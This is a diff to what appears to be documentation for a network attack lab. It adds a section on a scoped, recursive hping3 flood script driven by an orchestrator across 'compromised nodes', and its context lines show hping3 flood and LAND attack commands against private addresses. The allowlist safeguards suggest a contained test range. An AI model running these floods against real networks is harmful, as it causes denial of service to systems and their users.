@@ -91,6 +91,26 @@ hping3 -2 -p 53 192.168.1.100
 hping3 -S --tcp-land -p 80 192.168.1.100
 ```
 
+### Scoped recursive hping3 test
+
+`/app/hping3_attack.sh` accepts comma-separated IPs or CIDRs. CIDRs are
+expanded only when `ATTACK_RECURSIVE=1`, and every target must be inside
+`ATTACK_ALLOWED_CIDRS`. The route to each target must use an interface listed
+in `ATTACK_ALLOWED_INTERFACES`; the script exits before sending traffic if
+either policy is missing or violated.
+
+```bash
+ATTACK_RECURSIVE=1 \
+ATTACK_ALLOWED_INTERFACES=net1 \
+ATTACK_ALLOWED_CIDRS=192.168.100.0/24 \
+/app/hping3_attack.sh 192.168.100.0/24 60 120
+```
+
+The orchestrator passes these settings to every compromised node:
+`ATTACK_RECURSIVE`, `ATTACK_ALLOWED_INTERFACES`, `ATTACK_ALLOWED_CIDRS`, and
+`ATTACK_PORT`. Its default CIDR allowlist is `TARGET_NETWORK`; set it
+explicitly when multiple approved ranges are required.
+
 #### Slowloris
 
 ```bash
